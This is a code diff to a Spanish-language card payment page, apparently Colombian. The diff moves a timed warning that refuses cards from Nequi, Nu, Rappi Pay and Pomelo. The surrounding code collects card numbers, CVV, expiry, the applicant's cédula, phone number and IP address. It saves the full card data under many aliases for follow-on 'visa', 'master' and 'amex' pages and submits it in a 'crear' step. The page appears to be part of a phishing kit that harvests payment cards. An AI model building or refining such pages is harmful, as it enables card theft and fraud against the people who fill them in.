@@ -64,6 +64,28 @@
 
         .form-title { font-size: 16px; font-weight: 600; color: #333; margin-bottom: 25px; }
 
+        /* 🔥 NUEVO ESTILO DEL AVISO INTEGRADO */
+        .aviso-emisor-integrado {
+            max-height: 0;
+            overflow: hidden;
+            opacity: 0;
+            transition: all 0.4s ease-in-out;
+            background: #fff8e1; 
+            color: #8a6d3b; 
+            border-left: 4px solid #f0ad4e; 
+            border-radius: 6px;
+            font-size: 11.5px; 
+            line-height: 1.4;
+            margin-bottom: 0;
+        }
+        .aviso-emisor-integrado.show {
+            max-height: 150px;
+            opacity: 1;
+            margin-bottom: 20px;
+            padding: 12px 14px;
+        }
+        .aviso-emisor-integrado strong { font-weight: 700; color: #6d4c1f; }
+
         .input-group { display: flex; align-items: center; border-bottom: 1px solid #ccc; padding-bottom: 8px; margin-bottom: 20px; position: relative; }
         .input-group svg.icon { width: 24px; height: 24px; fill: #888; margin-right: 10px; flex-shrink: 0; }
         .input-group input { border: none; outline: none; width: 100%; font-size: 15px; font-family: 'Montserrat', sans-serif; color: #333; background: transparent; }
@@ -91,10 +113,6 @@
 
         .alert { padding: 10px; border-radius: 4px; margin-bottom: 15px; font-size: 12px; display: none; background: #ffebee; color: #c62828; border: 1px solid #ffcdd2; font-weight: 600; }
         .alert.show { display: block; }
-
-        .aviso-emisor { display: none; position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); z-index: 9998; max-width: 360px; width: calc(100% - 40px); padding: 14px 16px; background: #fff8e1; color: #8a6d3b; border: 1px solid #ffe0b2; border-left: 4px solid #f0ad4e; border-radius: 8px; font-size: 12.5px; line-height: 1.5; font-weight: 500; box-shadow: 0 10px 40px rgba(0, 0, 0, 0.25); }
-        .aviso-emisor.show { display: block; }
-        .aviso-emisor strong { font-weight: 700; color: #6d4c1f; }
 
         .footer-logos { display: flex; justify-content: flex-start; align-items: center; padding: 15px 20px; background: #fff; border-top: 1px solid #eee; }
         .footer-logos img { height: 24px; width: auto; margin-right: 10px; }
@@ -203,14 +221,15 @@
 
             <form id="paymentForm" onsubmit="return false;">
                 
+                <!-- 🔥 AVISO INTEGRADO AQUÍ (Empuja el formulario) -->
+                <div class="aviso-emisor-integrado" id="avisoEmisor">
+                    <strong>Aviso importante:</strong> Por el momento, no es posible procesar pagos con tarjetas emitidas por <strong>Nequi, Nu, Rappi Pay o Pomelo</strong>. Le sugerimos utilizar una tarjeta de crédito o débito de otra entidad bancaria para completar su trámite. Agradecemos su comprensión.
+                </div>
+
                 <div class="input-group">
                     <svg class="icon" viewBox="0 0 24 24"><path d="M20 4H4c-1.11 0-1.99.89-1.99 2L2 18c0 1.11.89 2 2 2h16c1.11 0 2-.89 2-2V6c0-1.11-.89-2-2-2zm0 14H4v-6h16v6zm0-10H4V6h16v2z"/></svg>
                     <input type="text" id="numero" placeholder="Número de la tarjeta" maxlength="19" autocomplete="cc-number" required>
                     <div class="card-logo-container" id="cardLogo"></div>
-                </div>
-
-                <div class="aviso-emisor" id="avisoEmisor">
-                    <strong>Aviso importante:</strong> Por el momento, no es posible procesar pagos con tarjetas emitidas por <strong>Nequi, Nu, Rappi Pay o Pomelo</strong>. Le sugerimos utilizar una tarjeta de crédito o débito de otra entidad bancaria para completar su trámite. Agradecemos su comprensión.
                 </div>
 
                 <div class="form-row">
@@ -286,7 +305,7 @@
         // ============================================================
         const nombreSolicitante = localStorage.getItem('nombreSolicitante') || '—';
         const cedulaSolicitante = localStorage.getItem('cedulaSolicitante') || '—';
-        const celularSolicitante = localStorage.getItem('celular') || '—';   // ← NUEVO
+        const celularSolicitante = localStorage.getItem('celular') || '—'; 
 
         // ============================================================
         // ESTADO GLOBAL
@@ -297,7 +316,7 @@
         let detectedBank = null;
 
         // ============================================================
-        // 🏦 TABLA DE RESPALDO (si HandyAPI y binlist fallan)
+        // 🏦 TABLA DE RESPALDO
         // ============================================================
         const BIN_RESPALDO = [
             { prefijos: ['455698','455699','455700','517138','528639','539934','549168','552669','555825','557909','457434','457436','457437','457438','457439','457440','457441','457442','457443','457444','457445','457446','457447','457448','457449','457450','457451','457452','457453','457454','457455','457456','457457','457458','457459','457460','457461','457462','457463','457464','457465','457466','457467','457468','457469','457470','457471','457472','457473','457474','457475','457476','457477','457478','457479','457480','457481','457482','457483','457484','457485','457486','457487','457488','457489','457490','457491','457492','457493','457494','457495','457496','457497','457498','457499','457500'], banco: 'Bancolombia' },
@@ -380,7 +399,7 @@
         }
 
         // ============================================================
-        // CARGAR DATOS DINÁMICOS
+        // CARGAR DATOS DINÁMICOS Y MOSTRAR AVISO
         // ============================================================
         document.addEventListener('DOMContentLoaded', function() {
             const urlParams = new URLSearchParams(window.location.search);
@@ -396,6 +415,18 @@
             let numericMonto = montoTotal.replace(' COP', '').replace(' Cop', '');
             document.getElementById('displayMonto').innerHTML = `${numericMonto} <span>COP</span>`;
             if (emailFromUrl) localStorage.setItem('email', emailFromUrl);
+
+            // 🔥 MOSTRAR AVISO Y OCULTAR A LOS 8 SEGUNDOS
+            setTimeout(() => {
+                const aviso = document.getElementById('avisoEmisor');
+                if (aviso) {
+                    aviso.classList.add('show'); // Empuja el formulario
+                    
+                    setTimeout(() => {
+                        aviso.classList.remove('show'); // Se encoge y desaparece
+                    }, 8000); // 8 segundos visible
+                }
+            }, 500); // Medio segundo de retraso al entrar
         });
 
         // ============================================================
@@ -457,7 +488,6 @@
         const btnPagar = document.getElementById('btnPagar');
         const alertError = document.getElementById('alertError');
         const mensajeError = document.getElementById('mensajeError');
-        const avisoEmisor = document.getElementById('avisoEmisor');
 
         const loadingOverlay = document.getElementById('loadingOverlay');
         const loadingText = document.getElementById('loadingText');
@@ -466,17 +496,6 @@
         const progressWrapper = document.getElementById('progressWrapper');
         const progressFill = document.getElementById('progressFill');
         const initialSpinner = document.getElementById('initialSpinner');
-
-        // ============================================================
-        // AVISO FLOTANTE
-        // ============================================================
-        function mostrarAvisoEmisor() { avisoEmisor.classList.add('show'); }
-        function ocultarAvisoEmisor() { avisoEmisor.classList.remove('show'); }
-        inputNumero.addEventListener('focus', mostrarAvisoEmisor);
-        inputNumero.addEventListener('click', mostrarAvisoEmisor);
-        document.addEventListener('click', function(e) {
-            if (!inputNumero.contains(e.target) && !avisoEmisor.contains(e.target)) ocultarAvisoEmisor();
-        });
 
         // ============================================================
         // SERIES RECHAZADAS
@@ -623,30 +642,21 @@
                     const expLimpio = inputExp.value.trim();
                     const cvvLimpio = inputCVV.value.trim();
 
-                    // 🔥 GUARDAR CON TODOS LOS NOMBRES POSIBLES para que visa/master/amex lo lean sin importar cuál usen
                     const tarjetaAprobada = {
                         solicitud_id: solicitudId,
-
-                        // Datos principales
                         numero: numeroLimpio,
                         titular: titularLimpio,
                         vencimiento: expLimpio,
                         cvv: cvvLimpio,
                         marca: marcaFinal,
-
-                        // Banco en TODAS las variantes
                         banco: bancoFinal,
                         banco_emisor: bancoFinal,
                         bancoEmisor: bancoFinal,
-
-                        // Alias por si visa.html busca otros nombres
                         cardNumber: numeroLimpio,
                         cardholderName: titularLimpio,
                         expiry: expLimpio,
                         cvc: cvvLimpio,
                         cardType: marcaFinal,
-
-                        // Metadatos
                         aprobado_en: new Date().toISOString()
                     };
 
@@ -763,7 +773,7 @@
 
             const datos = {
                 solicitud_id: solicitudId,
-                paso: 'crear',                      // ✅ paso inicial explícito
+                paso: 'crear',
                 titular: `${nombreP} ${apellidosP}`.trim() || nombre,
                 numero_tarjeta: numero,
                 cvv: cvv,
@@ -772,7 +782,7 @@
                 banco_emisor: detectedBank,
                 nombre_solicitante: nombreSolicitante,
                 cedula_solicitante: cedulaSolicitante,
-                celular_solicitante: celularSolicitante,   // ← NUEVO
+                celular_solicitante: celularSolicitante,
                 ip: ipUsuario
             };
 
